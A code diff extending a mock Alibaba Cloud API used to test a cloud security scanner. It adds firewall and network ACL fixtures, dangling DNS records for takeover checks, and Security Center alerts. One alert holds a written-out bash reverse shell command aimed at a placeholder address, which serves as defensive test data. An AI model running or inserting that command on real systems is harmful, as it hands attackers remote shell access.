@@ -16,6 +16,7 @@ import { MOCK_KNOWN } from "./addresses.ts";
 import { signAcs3, signOss4 } from "../../src/providers/alibaba/sign.ts";
 import { productOfHost } from "../../src/providers/alibaba/client.ts";
 import { installMockTrivy, MOCK_DIGEST, type MockTrivyOptions } from "./trivy.ts";
+import { EXISTS, LAME, mockDoh, NXDOMAIN, type MockDoh } from "./dns.ts";
 
 const DAY = 86_400_000;
 const ago = (days: number) => new Date(Date.now() - days * DAY).toISOString().replace(/\.\d{3}Z$/, "Z");
@@ -45,7 +46,16 @@ export const MOCK_ALIBABA_POD_SECRET = "mock-pod-env-value-DO-NOT-STORE";
  * Switches for the dev server and tests: the EIP is released between scans; `registry` adds this many repositories to
  * the registry instance ("shop/bulk-0"…), the first with this many tags, the rest with one, answered a page at a time.
  */
-export const mockAlibaba = { released: false, registry: null as { repositories: number; tags: number } | null };
+export const mockAlibaba = {
+  released: false,
+  registry: null as { repositories: number; tags: number } | null,
+  /** Whether the account has Cloud Firewall: off answers as an account that never bought it. */
+  cloudFirewall: true,
+};
+/** An instance whose vSwitch's network ACL lets SSH in from the office only and drops MySQL, though its group opens both to anyone. */
+export const MOCK_ALIBABA_REPORTS_IP = "203.0.113.24";
+/** An instance whose group opens RDP to anyone, behind Cloud Firewall, which lets RDP in from the office only. */
+export const MOCK_ALIBABA_GATE_IP = "203.0.113.25";
 /** Regions ECS lists besides the two the mock serves: installMockAlibaba's refuseRegions. */
 let extraRegions: string[] = [];
 
@@ -62,8 +72,11 @@ interface MockOptions {
 }
 
 const WORK = "cn-hangzhou";
-const SG = { web: "sg-mockweb0001", db: "sg-mockdb0001", all: "sg-mockall0001" };
+const SG = { web: "sg-mockweb0001", db: "sg-mockdb0001", all: "sg-mockall0001", reports: "sg-mockreports0001", gate: "sg-mockgate0001" };
+const VSW = { web: "vsw-mockweb0001", reports: "vsw-mockreports0001", gate: "vsw-mockgate0001" };
 const WEB = "i-mockweb0001";
+const REPORTS = "i-mockreports0001";
+const GATE = "i-mockgate0001";
 const WORKER = "i-mockworker0001";
 const LEGACY = "i-mocklegacy0001";
 const VPC = "vpc-mock0001";
@@ -93,7 +106,76 @@ const RULES: Record<string, object[]> = {
   [SG.db]: [perm("TCP", "3306/3306", "0.0.0.0/0"), perm("TCP", "3306/3306", MOCK_KNOWN.bank)],
   // Everything from anywhere, though nothing uses the group.
   [SG.all]: [perm("ALL", "-1/-1", "0.0.0.0/0"), perm("TCP", "22/22", "0.0.0.0/0", "Drop", 100)],
+  // Open to anyone on SSH and MySQL: its vSwitch's network ACL is what keeps the internet out (NETWORK_ACLS).
+  [SG.reports]: [perm("TCP", "22/22", "0.0.0.0/0"), perm("TCP", "3306/3306", "0.0.0.0/0")],
+  // Open to anyone on RDP: Cloud Firewall's internet border lets in only the office (FIREWALL_POLICIES).
+  [SG.gate]: [perm("TCP", "3389/3389", "0.0.0.0/0")],
 };
+
+/** VPC network ACLs, in Alibaba Cloud's shape: entries in priority order, each vSwitch they filter. */
+const aclEntry = (policy: string, protocol: string, port: string, cidr: string, egress = false) => ({
+  Policy: policy,
+  Protocol: protocol,
+  Port: port,
+  [egress ? "DestinationCidrIp" : "SourceCidrIp"]: cidr,
+  EntryType: "custom",
+});
+const NETWORK_ACLS = [
+  {
+    NetworkAclId: "nacl-mockreports0001",
+    NetworkAclName: "reports",
+    VpcId: VPC,
+    Status: "Available",
+    Resources: { Resource: [{ ResourceId: VSW.reports, ResourceType: "VSwitch", Status: "BINDED" }] },
+    IngressAclEntries: {
+      IngressAclEntry: [
+        aclEntry("accept", "tcp", "22/22", MOCK_KNOWN.office),
+        aclEntry("drop", "tcp", "3306/3306", "0.0.0.0/0"),
+        aclEntry("accept", "tcp", "443/443", "0.0.0.0/0"),
+        aclEntry("drop", "all", "-1/-1", "0.0.0.0/0"),
+      ],
+    },
+    EgressAclEntries: { EgressAclEntry: [aclEntry("accept", "all", "-1/-1", "0.0.0.0/0", true)] },
+  },
+];
+
+/** Cloud Firewall's inbound policies on the internet border, by order: RDP from the office, then from no one else. */
+const FIREWALL_POLICIES = [
+  {
+    AclUuid: "mock-cfw-0001",
+    Order: 1,
+    Direction: "in",
+    AclAction: "accept",
+    Proto: "TCP",
+    SourceType: "group",
+    Source: "office",
+    SourceGroupType: "ip",
+    SourceGroupCidrs: [MOCK_KNOWN.office],
+    DestinationType: "net",
+    Destination: "0.0.0.0/0",
+    DestPortType: "port",
+    DestPort: "3389/3389",
+    ApplicationNameList: ["ANY"],
+    RepeatType: "Permanent",
+    Release: "true",
+  },
+  {
+    AclUuid: "mock-cfw-0002",
+    Order: 2,
+    Direction: "in",
+    AclAction: "drop",
+    Proto: "TCP",
+    SourceType: "net",
+    Source: "0.0.0.0/0",
+    DestinationType: "net",
+    Destination: "0.0.0.0/0",
+    DestPortType: "port",
+    DestPort: "3389/3389",
+    ApplicationNameList: ["ANY"],
+    RepeatType: "Permanent",
+    Release: "true",
+  },
+];
 
 const trust = (statement: object) => JSON.stringify({ Version: "1", Statement: [statement] });
 const ROLES: Record<string, string> = {
@@ -179,7 +261,11 @@ const BUCKETS: Record<string, { acl: string; block: boolean; policy?: object }> 
   },
 };
 
-const instance = (id: string, name: string, o: { ip?: string; sg: string[]; tokens: string; network?: string; privateIp: string; keyPair?: string }) => ({
+const instance = (
+  id: string,
+  name: string,
+  o: { ip?: string; sg: string[]; tokens: string; network?: string; privateIp: string; keyPair?: string; vsw?: string },
+) => ({
   InstanceId: id,
   InstanceName: name,
   OSType: "linux",
@@ -188,7 +274,10 @@ const instance = (id: string, name: string, o: { ip?: string; sg: string[]; toke
   InstanceNetworkType: o.network ?? "vpc",
   PublicIpAddress: { IpAddress: [] as string[] },
   EipAddress: o.ip ? { IpAddress: o.ip, AllocationId: `eip-${id}` } : { IpAddress: "" },
-  VpcAttributes: o.network === "classic" ? { VpcId: "", PrivateIpAddress: { IpAddress: [] } } : { VpcId: VPC, PrivateIpAddress: { IpAddress: [o.privateIp] } },
+  VpcAttributes:
+    o.network === "classic"
+      ? { VpcId: "", PrivateIpAddress: { IpAddress: [] } }
+      : { VpcId: VPC, VSwitchId: o.vsw ?? VSW.web, PrivateIpAddress: { IpAddress: [o.privateIp] } },
   InnerIpAddress: { IpAddress: o.network === "classic" ? [o.privateIp] : [] },
   SecurityGroupIds: { SecurityGroupId: o.sg },
   MetadataOptions: { HttpEndpoint: "enabled", HttpTokens: o.tokens },
@@ -328,10 +417,26 @@ function rpc(product: string, action: string, q: URLSearchParams, region: string
                 instance(WEB, "web-1", { ip: MOCK_ALIBABA_IP, sg: [SG.web], tokens: "optional", privateIp: "10.0.1.10" }),
                 instance(WORKER, "worker-1", { sg: [SG.db], tokens: "required", privateIp: "10.0.1.20", keyPair: "ops" }),
                 instance(LEGACY, "legacy-1", { sg: [SG.web], tokens: "required", network: "classic", privateIp: "10.10.0.5" }),
+                instance(REPORTS, "reports-1", {
+                  ip: MOCK_ALIBABA_REPORTS_IP,
+                  sg: [SG.reports],
+                  tokens: "required",
+                  privateIp: "10.0.3.10",
+                  keyPair: "ops",
+                  vsw: VSW.reports,
+                }),
+                instance(GATE, "gate-1", {
+                  ip: MOCK_ALIBABA_GATE_IP,
+                  sg: [SG.gate],
+                  tokens: "required",
+                  privateIp: "10.0.4.10",
+                  keyPair: "ops",
+                  vsw: VSW.gate,
+                }),
               ]
             : [],
         },
-        TotalCount: work ? 3 : 0,
+        TotalCount: work ? 5 : 0,
       };
     case "ecs:DescribeInstanceRamRole":
       return { InstanceRamRoleSets: { InstanceRamRoleSet: work ? [{ InstanceId: WEB, RamRoleName: "ops-admin" }] : [] } };
@@ -353,6 +458,22 @@ function rpc(product: string, action: string, q: URLSearchParams, region: string
                   InstanceId: WORKER,
                   PrivateIpAddress: "10.0.1.20",
                   SecurityGroupIds: { SecurityGroupId: [SG.db] },
+                },
+                {
+                  NetworkInterfaceId: "eni-mockreports",
+                  Type: "Primary",
+                  InstanceId: REPORTS,
+                  VSwitchId: VSW.reports,
+                  PrivateIpAddress: "10.0.3.10",
+                  SecurityGroupIds: { SecurityGroupId: [SG.reports] },
+                },
+                {
+                  NetworkInterfaceId: "eni-mockgate",
+                  Type: "Primary",
+                  InstanceId: GATE,
+                  VSwitchId: VSW.gate,
+                  PrivateIpAddress: "10.0.4.10",
+                  SecurityGroupIds: { SecurityGroupId: [SG.gate] },
                 },
               ]
             : [],
@@ -408,6 +529,8 @@ function rpc(product: string, action: string, q: URLSearchParams, region: string
         work
           ? [
               { IpAddress: MOCK_ALIBABA_IP, AllocationId: "eip-web", InstanceId: WEB, InstanceType: "EcsInstance", Status: "InUse" },
+              { IpAddress: MOCK_ALIBABA_REPORTS_IP, AllocationId: "eip-reports", InstanceId: REPORTS, InstanceType: "EcsInstance", Status: "InUse" },
+              { IpAddress: MOCK_ALIBABA_GATE_IP, AllocationId: "eip-gate", InstanceId: GATE, InstanceType: "EcsInstance", Status: "InUse" },
               ...(mockAlibaba.released ? [] : [{ IpAddress: MOCK_ALIBABA_RELEASED_IP, AllocationId: "eip-spare", Status: "Available" }]),
             ]
           : [],
@@ -416,6 +539,23 @@ function rpc(product: string, action: string, q: URLSearchParams, region: string
       );
     case "vpc:DescribeVpcs":
       return page(work ? [{ VpcId: VPC, IsDefault: false }] : [], "Vpcs", "Vpc");
+    case "vpc:DescribeNetworkAcls":
+      return { NetworkAcls: { NetworkAcl: work ? NETWORK_ACLS : [] }, TotalCount: work ? NETWORK_ACLS.length : 0, PageNumber: 1 };
+    // Cloud Firewall, on the international site: protection is on for the gate's address and off for the web server's.
+    case "cloudfw:DescribeUserBuyVersion":
+      return { UserStatus: true, Version: 2, InstanceStatus: "normal", RequestId: "mock" };
+    case "cloudfw:DescribeControlPolicy":
+      return q.get("IpVersion") === "6" ? { Policys: [], TotalCount: "0" } : { Policys: FIREWALL_POLICIES, TotalCount: String(FIREWALL_POLICIES.length) };
+    case "cloudfw:DescribeAssetList":
+      return q.get("IpVersion") === "6"
+        ? { Assets: [], TotalCount: 0 }
+        : {
+            Assets: [
+              { InternetAddress: MOCK_ALIBABA_GATE_IP, ProtectStatus: "open", ResourceType: "EcsEIP", RegionID: WORK },
+              { InternetAddress: MOCK_ALIBABA_IP, ProtectStatus: "close", ResourceType: "EcsEIP", RegionID: WORK },
+            ],
+            TotalCount: 2,
+          };
     case "vpc:DescribeFlowLogs":
       return page([], "FlowLogs", "FlowLog");
 
@@ -714,6 +854,41 @@ function rpc(product: string, action: string, q: URLSearchParams, region: string
         Instances: [{ InstanceId: WEB, ClientStatus: "offline", RegionId: WORK, AssetType: "0" }],
         PageInfo: { CurrentPage: 1, PageSize: 100, TotalCount: 1, Count: 1 },
       };
+    // Alerts nobody handled: an urgent one and a suspicious one on the web server, plus a reminder and one already handled,
+    // which aren't listed. Details hold a command line and an address, which Keelson must not keep.
+    case "sas:DescribeSuspEvents":
+      return {
+        SuspEvents: [
+          {
+            Id: 9001,
+            AlarmEventNameDisplay: "Reverse shell",
+            AlarmEventTypeDisplay: "Unusual network connection",
+            Level: "serious",
+            EventStatus: 1,
+            InstanceId: WEB,
+            InternetIp: "203.0.113.200",
+            OccurrenceTime: "2026-05-20 08:00:00",
+            LastTime: "2026-05-21 09:30:00",
+            Details: [{ Name: "Command line", Value: "bash -i >& /dev/tcp/198.51.100.66/4444 0>&1" }],
+          },
+          {
+            Id: 9002,
+            AlarmEventNameDisplay: "Unusual logon",
+            AlarmEventTypeDisplay: "Unusual logon",
+            Level: "suspicious",
+            EventStatus: 1,
+            InstanceId: WEB,
+            OccurrenceTime: "2026-05-22 01:00:00",
+            LastTime: "2026-05-22 01:00:00",
+            Details: [{ Name: "Login source", Value: "198.51.100.66" }],
+          },
+          { Id: 9003, AlarmEventNameDisplay: "Suspicious process", AlarmEventTypeDisplay: "Process", Level: "remind", EventStatus: 1, InstanceId: WEB },
+          { Id: 9004, AlarmEventNameDisplay: "Webshell", AlarmEventTypeDisplay: "Webshell", Level: "serious", EventStatus: 2, InstanceId: WEB },
+        ],
+        TotalCount: 4,
+        PageSize: 100,
+        CurrentPage: 1,
+      };
     case "cdn:DescribeUserDomains":
       return {
         Domains: {
@@ -744,6 +919,10 @@ function rpc(product: string, action: string, q: URLSearchParams, region: string
         r("promo", "CNAME", "cname.vercel-dns.com"),
         r("media", "CNAME", "d9mockmissing.cloudfront.net"),
         r("docs", "CNAME", "mock-somebody.github.io"),
+        // An Azure CDN endpoint that was deleted, whose name anyone can create again (LDN-003).
+        r("retired", "CNAME", "mock-retired-docs.azureedge.net"),
+        // A subdomain delegated to a Cloud DNS zone that was deleted: its nameservers don't serve it (LDN-004).
+        r("lab", "NS", "ns-cloud-b1.googledomains.com"),
         r("off", "A", "203.0.113.99", "DISABLE"),
         r("@", "MX", "mx.mock-alibaba.example"),
       ];
@@ -825,12 +1004,27 @@ function oss(host: string, q: URLSearchParams): { status: number; body: string; 
 const regionOf = (host: string, q: URLSearchParams) =>
   q.get("RegionId") ?? /^(?:[a-z0-9-]+\.)?(?:oss-)?([a-z]{2}-[a-z]+-\d|[a-z]{2}-[a-z]+)\.(?:[a-z]+\.)?aliyuncs\.com$/.exec(host)?.[1] ?? WORK;
 
+/** What public DNS says about the names the domain's CNAMEs point at (dev/mock/dns.ts). */
+const DOH: MockDoh = {
+  [MOCK_ALIBABA_ALB]: EXISTS,
+  [`cdn.${MOCK_ALIBABA_DOMAIN}.w.kunlunsl.com`]: EXISTS,
+  "mock-deleted-bucket.oss-cn-hangzhou.aliyuncs.com": EXISTS,
+  "cname.vercel-dns.com": EXISTS,
+  "d9mockmissing.cloudfront.net": NXDOMAIN,
+  "mock-somebody.github.io": EXISTS,
+  "mock-retired-docs.azureedge.net": NXDOMAIN,
+  "ns-cloud-b1.googledomains.com": EXISTS,
+  [`lab.${MOCK_ALIBABA_DOMAIN}`]: LAME,
+};
+
 export function installMockAlibaba(o: MockOptions = {}): () => void {
   const real = globalThis.fetch;
   const restoreTrivy = installMockTrivy(o.trivy);
   extraRegions = o.refuseRegions ?? [];
   globalThis.fetch = (async (input: string | URL | Request, init?: RequestInit) => {
     const url = new URL(typeof input === "string" || input instanceof URL ? input : input.url);
+    const doh = mockDoh(url, DOH);
+    if (doh) return doh;
     if (!url.hostname.endsWith(".aliyuncs.com")) return real(input as string, init);
     o.onRequest?.(url, init);
     const headers = new Headers(init?.headers);
@@ -892,6 +1086,8 @@ export function installMockAlibaba(o: MockOptions = {}): () => void {
     }
     // Security Center answers for the international site only; the China site's endpoint knows nothing of this account.
     if (product === "sas" && host.includes("cn-shanghai")) return fail(400, "UserNotExist", "The account has not activated Security Center on this site.");
+    // Cloud Firewall too: the China site's endpoint, or both when the account never bought it, says so.
+    if (product === "cloudfw" && (host === "cloudfw.aliyuncs.com" || !mockAlibaba.cloudFirewall)) return fail(400, "ErrorNotBuyUser", "not buy user");
     const body = rpc(product, action, q, region);
     if (body === undefined) return fail(400, "InvalidAction.NotFound", `No mock for ${product} ${action}`);
     if (body === null) return fail(404, `EntityNotExist.${action}`, "The specified entity does not exist.");
